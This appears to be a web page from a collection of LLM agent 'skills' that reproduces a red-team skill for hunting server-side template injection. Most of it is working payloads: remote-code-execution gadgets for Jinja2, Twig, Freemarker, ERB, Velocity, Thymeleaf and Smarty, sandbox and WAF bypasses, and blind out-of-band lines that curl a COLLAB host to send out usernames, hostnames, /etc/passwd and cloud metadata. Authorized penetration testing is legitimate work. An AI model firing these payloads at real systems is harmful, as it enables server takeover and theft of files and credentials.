@@ -1,0 +1,138 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt server-side template injection (SSTI) across Jinja2 (Flask/Django), Twig (Symfony), Freemarker (Java), ERB (Rails), Spring, Velocity, Mako, Thymeleaf, Smarty. Detection probes use double-curly and dollar-curly math">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Jinja2 — exfil via DNS · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Jinja2 — exfil via DNS</h1>
+<p class="lede">Hunt server-side template injection (SSTI) across Jinja2 (Flask/Django), Twig (Symfony), Freemarker (Java), ERB (Rails), Spring, Velocity, Mako, Thymeleaf, Smarty. Detection probes use double-curly and dollar-curly math</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-ssti-7f5ca7787c/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-ssti-7f5ca7787c-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ssti/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ssti/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><p>Use when the target has any endpoint that renders user-controlled input through a server-side template engine. SSTI is one of the fastest paths to RCE — detection is a single <code>{{7*7}}</code> and escalation typically requires one more payload. SSTI detection is reliable because template expressions evaluate BEFORE HTML encoding, so the result <code>49</code> appears in the rendered output even if the surrounding page is properly escaped.</p><p><strong>Triggering contexts:</strong> email templates (order confirmations, password resets, welcome emails), PDF/report generators, CMS preview features (page builder previews, theme editors), error pages that reflect user input, profile bio/name/description fields rendered by server-side templates, URL path parameters reflected in templates, and inline translation strings with interpolation.</p><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-text"># Jinja2 — exfil via DNS
+{{lipsum.__globals__.os.popen(&#x27;nslookup $(whoami).COLLAB&#x27;).read()}}
+
+# Twig — exfil via HTTP
+{{_self.env.registerUndefinedFilterCallback(&quot;system&quot;)}}
+{{_self.env.getFilter(&quot;curl http://COLLAB/blind-ssti&quot;)}}
+
+# Freemarker — exfil via URL
+${&quot;&quot;.getClass().forName(&quot;java.lang.Runtime&quot;).getMethod(&quot;exec&quot;,&quot;&quot;.getClass()).invoke(
+  &quot;&quot;.getClass().forName(&quot;java.lang.Runtime&quot;).getMethod(&quot;getRuntime&quot;).invoke(null),
+  &quot;curl http://COLLAB/blind-fm&quot;)}
+
+# ERB — exfil via open3
+&lt;%= Open3.popen3(&#x27;curl http://COLLAB/erb-blind&#x27;).read %&gt;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Quick Reference</h4><pre><code class="language-text"># Detection polyglot — try this in EVERY user-controlled field
+{{7*7}}${7*7}#{7*7}&lt;%= 7*7 %&gt;*{7*7}
+# Expectation: 49 appears in the response (or 7777777 for Jinja2 string repetition)
+
+# Fingerprint engine
+{{7*&#x27;7&#x27;}}         # 7777777 = Jinja2 (Python), 49 = Twig (PHP)
+${7*7}            # 49 = Freemarker, Velocity, Mako (all use ${...})
+&lt;%= 7*7 %&gt;        # 49 = ERB (Ruby)
+*{7*7}            # 49 = Spring Thymeleaf
+
+# Blind RCE detection (OOB callback instead of output)
+{{ lipsum__globals__.os.popen(&#x27;nslookup $(whoami).COLLAB&#x27;).read() }}  # Jinja2</code></pre><h4>Step-by-Step Hunting Methodology</h4><h5>Phase 1 — Detection &amp; Fingerprinting</h5><ol><li><strong>Identify reflection points</strong> — Every field where user input appears in rendered output: name fields, bio, email templates, error messages, URL parameters, search queries.</li><li><strong>Send polyglot probe</strong> — Submit <code>{{7*7}}${7*7}#{7*7}&lt;%= 7*7 %&gt;*{7*7}</code> in each candidate field. Look for <code>49</code> in the response body — this is a reliable signal because template expressions evaluate BEFORE HTML escaping.</li><li><strong>Engine fingerprinting</strong> — Once SSTI is confirmed, determine the engine:<ul><li><code>{{7*&#x27;7&#x27;}}</code> → <code>7777777</code> = <strong>Jinja2</strong> (Python string repetition); <code>49</code> = <strong>Twig</strong> (PHP numeric coercion)</li><li><code>${7*7}</code> → <code>49</code> = <strong>Freemarker/Spring/Velocity/Mako</strong></li><li><code>&lt;%= 7*7 %&gt;</code> → <code>49</code> = <strong>ERB</strong> (Ruby on Rails)</li><li><code>*{7*7}</code> → <code>49</code> = <strong>Thymeleaf</strong> (Spring/Java)</li><li><code>${7*7}</code> in header/cookie context → <strong>Spring Boot</strong> with sensitive properties via <code>${user.name}</code></li></ul></li><li><strong>Error-reveal technique</strong> — Submit an intentionally malformed expression (<code>{{badger</code> without closing braces) — the error message often reveals the engine name, framework version, and file paths.</li><li><strong>Context analysis</strong> — Determine if the injection is in HTML context, attribute context, JavaScript context, or blind (only the output is used, not reflected).</li></ol><h5>Phase 2 — Escalation to RCE</h5><p>Once the engine is fingerprinted, escalate using engine-specific RCE payloads:</p><p><strong>Jinja2 (Python/Flask/Django):</strong></p><pre><code class="language-python"># Basic RCE
+{{config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;id&#x27;).read()}}
+
+# Class walker (if config is restricted)
+{{&#x27;&#x27;.__class__.__mro__[1].__subclasses__()}}
+
+# Blind RCE with OOB
+{{lipsum.__globals__[&#x27;os&#x27;].popen(&#x27;curl http://COLLAB/ssti-rce&#x27;).read()}}
+
+# File read
+{{get_flashed_messages.__globals__.__builtins__.open(&#x27;/etc/passwd&#x27;).read()}}</code></pre><p><strong>Twig (PHP/Symfony):</strong></p><pre><code class="language-php">{{_self.env.registerUndefinedFilterCallback(&quot;exec&quot;)}}
+{{_self.env.getFilter(&quot;id&quot;)}}
+
+# OOB callback
+{{_self.env.registerUndefinedFilterCallback(&quot;system&quot;)}}
+{{_self.env.getFilter(&quot;curl http://COLLAB/twig-rce&quot;)}}</code></pre><p><strong>Freemarker (Java):</strong></p><pre><code class="language-java">&lt;#assign ex=&quot;freemarker.template.utility.Execute&quot;?new()&gt;${ex(&quot;id&quot;)}
+
+# OOB
+${&quot;&quot;.getClass().forName(&quot;java.lang.Runtime&quot;).getMethod(&quot;exec&quot;,&quot;&quot;.getClass()).invoke(&quot;&quot;.getClass().forName(&quot;java.lang.Runtime&quot;).getMethod(&quot;getRuntime&quot;).invoke(null),&quot;curl http://COLLAB/fm-rce&quot;)}</code></pre><p><strong>ERB (Ruby on Rails):</strong></p><pre><code class="language-ruby">&lt;%= system(&quot;id&quot;) %&gt;
+&lt;%= `id` %&gt;
+&lt;%= IO.popen(&quot;id&quot;).read() %&gt;</code></pre><p><strong>Velocity (Java):</strong></p><pre><code class="language-java">#set($str=$class.inspect(&quot;java.lang.String&quot;).split(&quot;&quot;))
+#set($rt=$class.inspect(&quot;java.lang.Runtime&quot;).getRuntime())
+$rt.exec(&quot;id&quot;)</code></pre><p><strong>Spring Boot / Thymeleaf:</strong></p><pre><code class="language-java">${T(java.lang.Runtime).getRuntime().exec(&quot;id&quot;)}
+${#rt = @java.lang.Runtime@getRuntime(),#rt.exec(&quot;id&quot;)}</code></pre><p><strong>Smarty (PHP):</strong></p><pre><code class="language-php">{php}echo shell_exec(&quot;id&quot;);{/php}
+{system(&#x27;id&#x27;)}</code></pre><h5>Phase 3 — Blind SSTI Detection</h5><p>When SSTI output isn&#x27;t reflected but the template still evaluates (email templates, PDF generation), use OOB detection:</p><pre><code class="language-text"># Jinja2 — exfil via DNS
+{{lipsum.__globals__.os.popen(&#x27;nslookup $(whoami).COLLAB&#x27;).read()}}
+
+# Twig — exfil via HTTP
+{{_self.env.registerUndefinedFilterCallback(&quot;system&quot;)}}
+{{_self.env.getFilter(&quot;curl http://COLLAB/blind-ssti&quot;)}}
+
+# Freemarker — exfil via URL
+${&quot;&quot;.getClass().forName(&quot;java.lang.Runtime&quot;).getMethod(&quot;exec&quot;,&quot;&quot;.getClass()).invoke(
+  &quot;&quot;.getClass().forName(&quot;java.lang.Runtime&quot;).getMethod(&quot;getRuntime&quot;).invoke(null),
+  &quot;curl http://COLLAB/blind-fm&quot;)}
+
+# ERB — exfil via open3
+&lt;%= Open3.popen3(&#x27;curl http://COLLAB/erb-blind&#x27;).read %&gt;</code></pre><h5>Phase 4 — Chaining</h5><pre><code class="language-text"># SSTI → RCE → internal network scan
+{{lipsum.__globals__.os.popen(&#x27;curl http://COLLAB/$(hostname)&#x27;).read()}}
+
+# SSTI → file exfil
+{{lipsum.__globals__.os.popen(&#x27;curl -F &quot;file=@/etc/passwd&quot; http://COLLAB/exfil&#x27;).read()}}
+
+# SSTI → cloud metadata
+{{lipsum.__globals__.os.popen(&#x27;curl http://169.254.169.254/latest/meta-data/&#x27;).read()}}</code></pre><h4>Attack Surface Signals</h4><p><strong>URL/Sink Patterns:</strong></p><pre><code>/profile/name, /preview, /render, /email-template, /invoice, /report
+?name=, ?template=, ?content=, ?body=, ?message=, ?title=
+/profile/settings/bio, /admin/email-templates/edit, /cms/preview</code></pre><p><strong>Response/Error Signals:</strong></p><pre><code>Error: &quot;Template &#x27;{{user_input}}&#x27; not found&quot;  → Twig (Symfony)
+Error: &quot;org.springframework.expression.spel&quot;  → Spring/Thymeleaf
+Error: &quot;Method __construct not found&quot;         → Smarty
+Error: &quot;Undefined variable: 7*7&quot;              → Smarty
+Response contains rendered math expression    → SSTI confirmed</code></pre><p><strong>Tech Stack Signals:</strong></p><ul><li><code>X-Powered-By: Express</code> + Node.js → Pug, EJS, Handlebars</li><li><code>X-Powered-By: Phusion Passenger</code> → Ruby ERB</li><li><code>Server: Apache</code> + <code>X-Powered-By: PHP</code> → Twig, Smarty</li><li><code>Server: Apache Tomcat</code> → Freemarker, Velocity, Thymeleaf</li><li>Django/Flask → Jinja2 (default template engine)</li><li>Email template editors, CMS page builders, PDF generation services</li></ul><h4>Common Root Causes</h4><ol><li><strong>Trusting user input in template contexts</strong> — Developers pass user-controlled strings into <code>render_template_string()</code> (Flask), <code>Template()</code> (Jinja2), <code>$twig-&gt;render()</code> (Symfony), or <code>str.format()</code> with template syntax without sandboxing.</li><li><strong>Email template rendering</strong> — Order confirmations, password resets, welcome emails that interpolate user name/input into templates before sending. The SSTI is blind (emailed to user, not reflected in browser), making it harder to detect but equally exploitable.</li><li><strong>CMS preview/page builder features</strong> — Drag-and-drop page builders that store template fragments and render them server-side. The preview endpoint is often the SSTI sink.</li><li><strong>Inline translation systems</strong> — Rails <code>t()</code> helper with interpolation: <code>t(&#x27;welcome&#x27;, name: user_input)</code> marks translation strings as HTML-safe by default, enabling SSTI through locale keys.</li><li><strong>Error pages reflecting input</strong> — 404 handlers that echo the path into a template, 500 error pages showing the error message in a template.</li><li><strong>Developer debug endpoints</strong> — <code>/render</code>, <code>/template-test</code>, <code>/email-preview</code> left enabled in production.</li></ol><h4>Bypass Techniques</h4><p><strong>Defense:</strong> Blacklisted characters (<code>{</code>, <code>}</code>, <code>$</code>) <strong>Bypass:</strong> Try alternative syntaxes — Twig <code>{% ... %}</code>, Jinja2 <code>{% ... %}</code>, Freemarker <code>&lt;#if ...&gt;</code>, alternate delimiter syntax depending on engine configuration.</p><p><strong>Defense:</strong> Sandboxed template engine <strong>Bypass:</strong> Sandbox restrictions are often engine-specific and incomplete. For Jinja2 SandboxedEnvironment, try <code>{{lipsum.__globals__}}</code> — the <code>lipsum</code> function is accessible in the default globals. For Twig sandbox, try <code>{{_self.env.registerUndefinedFilterCallback(&quot;exec&quot;)}}</code>.</p><p><strong>Defense:</strong> Output filtering / HTML encoding <strong>Bypass:</strong> SSTI evaluation happens BEFORE HTML encoding — the expression result <code>49</code> appears even if the page escapes HTML. Use OOB/DNS callbacks for blind execution confirmation.</p><p><strong>Defense:</strong> WAF blocking SSTI patterns <strong>Bypass:</strong> Use alternative RCE payloads — Jinja2 <code>{% print(...) %}</code> instead of <code>{{ ... }}</code>, Freemarker <code>&lt;#assign&gt;</code> instead of <code>${ ... }</code>, or split payloads across parameters.</p><p><strong>Defense:</strong> Length limits on input <strong>Bypass:</strong> Use short payload primitives — Jinja2 <code>{{lipsum.__globals__.os.popen(&#x27;id&#x27;).read()}}</code> is ~50 chars. For longer chains, use POST bodies instead of GET parameters.</p><h4>Real Examples</h4><p><strong>Scenario A — Email Template SSTI → RCE (E-commerce Platform)</strong> A major e-commerce platform&#x27;s order confirmation email included the customer&#x27;s name in a server-rendered Jinja2 template. The attacker registered with a username containing <code>{{config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;curl http://COLLAB/$(hostname)&#x27;).read()}}</code>. When the order confirmation was generated and emailed, the template engine evaluated the expression — executing the system command and sending the hostname to the attacker&#x27;s collaborator. Impact: RCE on the email rendering server, which had access to the full customer database and order processing pipeline.</p><p><strong>Scenario B — CMS Page Builder SSTI (Freemarker → RCE)</strong> A Java-based CMS allowed editors with limited privileges to preview page templates. The Freemarker template engine was configured to allow <code>${ ... }</code> expressions in template fragments. An editor crafted a template snippet containing <code>&lt;#assign ex=&quot;freemarker.template.utility.Execute&quot;?new()&gt;${ex(&quot;id&quot;)}</code>, which executed when the preview was rendered. Impact: privilege escalation from editor to OS-level RCE on the CMS application server.</p><p><strong>Scenario C — PDF Generator SSTI (Blind ERB → RCE)</strong> A Ruby on Rails application generated PDF invoices using a server-side template. The invoice included the customer&#x27;s name and address. An attacker submitted an address with <code>&lt;%= system(&quot;curl -F &#x27;data=@/etc/passwd&#x27; http://COLLAB/exfil&quot;) %&gt;</code>. When the PDF was generated, the ERB template executed the command, exfiltrating the server&#x27;s password file. Impact: full server compromise via a blind SSTI in the PDF generation pipeline.</p><h5>Phase 5 — Engine Fingerprint Table</h5><p>Use differential probes on math expressions to identify the template engine before attempting RCE:</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Probe</th><th scope="col" style="text-align:left">Jinja2</th><th scope="col" style="text-align:left">Twig</th><th scope="col" style="text-align:left">Freemarker</th><th scope="col" style="text-align:left">Velocity</th><th scope="col" style="text-align:left">ERB</th><th scope="col" style="text-align:left">EJS</th><th scope="col" style="text-align:left">Pug</th></tr></thead><tbody><tr><td style="text-align:left"><code>{{7*7}}</code></td><td style="text-align:left">49</td><td style="text-align:left">49</td><td style="text-align:left">49</td><td style="text-align:left">49</td><td style="text-align:left">—</td><td style="text-align:left">49</td><td style="text-align:left">—</td></tr><tr><td style="text-align:left"><code>${7*7}</code></td><td style="text-align:left">${7*7}</td><td style="text-align:left">${7*7}</td><td style="text-align:left">49</td><td style="text-align:left">49</td><td style="text-align:left">—</td><td style="text-align:left">${7*7}</td><td style="text-align:left">—</td></tr><tr><td style="text-align:left"><code>&lt;%=7*7%&gt;</code></td><td style="text-align:left">&lt;%=7*7%&gt;</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">49</td><td style="text-align:left">49</td><td style="text-align:left">—</td></tr><tr><td style="text-align:left"><code>#{7*7}</code></td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">49*7 (literal)</td><td style="text-align:left">—</td><td style="text-align:left">49</td><td style="text-align:left">—</td><td style="text-align:left">—</td></tr><tr><td style="text-align:left"><code>a{*comment*}b</code></td><td style="text-align:left">—</td><td style="text-align:left">ab</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">—</td></tr><tr><td style="text-align:left"><code>#{7*7}</code></td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left"><code>7*7</code> (string)</td><td style="text-align:left">—</td><td style="text-align:left">—</td><td style="text-align:left">—</td></tr></tbody></table></div><h5>Phase 6 — Engine-Specific RCE Gadgets</h5><p><strong>Jinja2 (Python):</strong></p><pre><code class="language-python"># Class walker (no globals)
+{{ &#x27;&#x27;.__class__.__mro__[1].__subclasses__()[N].__init__.__globals__[&#x27;os&#x27;].popen(&#x27;id&#x27;).read() }}
+
+# Attr filter bypass (WAF evasion)
+{{ request|attr(&#x27;application&#x27;)|attr(&#x27;__self__&#x27;)|attr(&#x27;_get_data_for_json&#x27;)|attr(&#x27;__self__&#x27;) }}
+
+# lipsum globals access
+{{ lipsum.__globals__[&#x27;os&#x27;].popen(&#x27;id&#x27;).read() }}</code></pre><p><strong>Twig (PHP):</strong></p><pre><code class="language-php">{{ _self.env.registerUndefinedFilterCallback(&#x27;exec&#x27;) }}{{ _self.env.getFilter(&#x27;id&#x27;) }}
+{{ [&#x27;id&#x27;]|filter(&#x27;system&#x27;) }}</code></pre><p><strong>Freemarker (Java):</strong></p><pre><code class="language-java">&lt;#assign ex=&quot;freemarker.template.utility.Execute&quot;?new()&gt; ${ ex(&quot;id&quot;) }
+${&quot;freemarker.template.utility.ObjectConstructor&quot;?new()(&quot;java.lang.ProcessBuilder&quot;,&quot;id&quot;).start()}</code></pre><p><strong>Velocity (Java):</strong></p><pre><code class="language-java">#set($s=&quot;&quot;) #set($stringClass=$s.getClass()) #set($rt=$stringClass.forName(&quot;java.lang.Runtime&quot;)) $rt.getRuntime().exec(&quot;id&quot;)</code></pre><p><strong>ERB (Ruby):</strong></p><pre><code class="language-ruby">&lt;%= `id` %&gt;
+&lt;%= system(&quot;curl http://COLLAB/$(id)&quot;) %&gt;</code></pre><h4>Pitfalls</h4><ul><li><strong>SSTI without code execution</strong> — <code>{{7*7}}</code> returning 49 proves template injection. Need to escalate to code execution (RCE) or file read for impact.</li><li><strong>Sandboxed template engines</strong> — Jinja2 sandbox, Twig sandbox, etc. require specific bypass techniques. Don&#x27;t assume unsandboxed execution.</li><li><strong>Template engine misidentification</strong> — Jinja2 vs Twig vs Freemarker have different syntax. <code>{{7*7}}</code> works on multiple engines. Fingerprint first.</li><li><strong>Blind SSTI</strong> — if output is not reflected, use time-based or OOB techniques. <code>{% import os %}{{os.popen(&#x27;sleep 10&#x27;).read()}}</code> for blind RCE.</li></ul><hr><h4>Verification</h4><ul><li>In-band confirmation requires arithmetic evaluation (<code>{{7*7}}</code> renders <code>49</code>), not mere reflection.</li><li>Blind confirmation requires an OOB callback from the template runtime.</li><li>The engine fingerprint and exact payload/response are recorded beneath <code>${OUTPUT_DIR:-./output}</code>.</li></ul><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-rce</code></strong> — SSTI is the easiest path to RCE on Python/Ruby/PHP/Java stacks because the template language already exposes the runtime. Chain primitive: Jinja2 <code>{{config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;id&#x27;).read()}}</code> or Freemarker <code>&lt;#assign x=&quot;freemarker.template.utility.Execute&quot;?new()&gt;${x(&quot;id&quot;)}</code> → unauthenticated RCE as the rendering worker. Always escalate fingerprint → class-walker → cmd exec.</li><li><strong><code>hunt-xss</code></strong> — When the template engine sandboxes the runtime (or you only get the rendered output back as HTML), the same <code>{{7*7}}</code> reflection often still yields stored XSS. Chain primitive: sandboxed Jinja2 SSTI without escapes → inject <code>&lt;script&gt;</code> into rendered email template → stored XSS hitting every recipient who views the message.</li><li><strong><code>hunt-ssrf</code></strong> — Template engines often expose URL fetchers/filters before they expose the runtime, giving you SSRF before RCE. Chain primitive: Twig <code>{{ include(&#x27;http://169.254.169.254/latest/meta-data/iam/security-credentials/&#x27;) }}</code> or Jinja2 with <code>url_for</code>/custom filters → AWS metadata exfil → cloud creds.</li><li><strong><code>hunt-file-upload</code></strong> — Office docs, SVGs, and email templates uploaded by the user are common SSTI surfaces (the server re-renders them). Chain primitive: upload a DOCX whose <code>word/document.xml</code> contains <code>${T(java.lang.Runtime).getRuntime().exec(&quot;id&quot;)}</code> to a Velocity/Freemarker-driven mail-merge → RCE.</li><li><strong><code>security-arsenal</code></strong> — Reach for the engine-specific escape payload tree: Jinja2 class-walker variants (<code>__subclasses__()[N]</code> index hunting), Twig <code>_self.env</code> registerUndefinedFilterCallback, Freemarker <code>?new()</code> Execute, ERB backticks, Velocity <code>$class.inspect</code>, Smarty <code>{php}...{/php}</code>, plus the WAF-bypass variants (<code>{{request|attr(&#x27;application&#x27;)|...}}</code>, Unicode escapes, <code>{%print(...)%}</code>).</li><li><strong><code>triage-validation</code></strong> — Apply the Pre-Severity Gate before claiming Critical RCE. A <code>{{7*7}} → 49</code> reflection inside a sandboxed engine (e.g., Twig sandbox mode, Jinja2 SandboxedEnvironment with no escape) is Medium SSTI, not Critical RCE. Prove <code>id</code>/OOB DNS callback with a unique marker before writing the report.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ssti">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-ssti</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 b9097a5d0b0e1aac6f047420d1b78d2453b8bab4e9a40dfe1af49bf14b2a8827</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
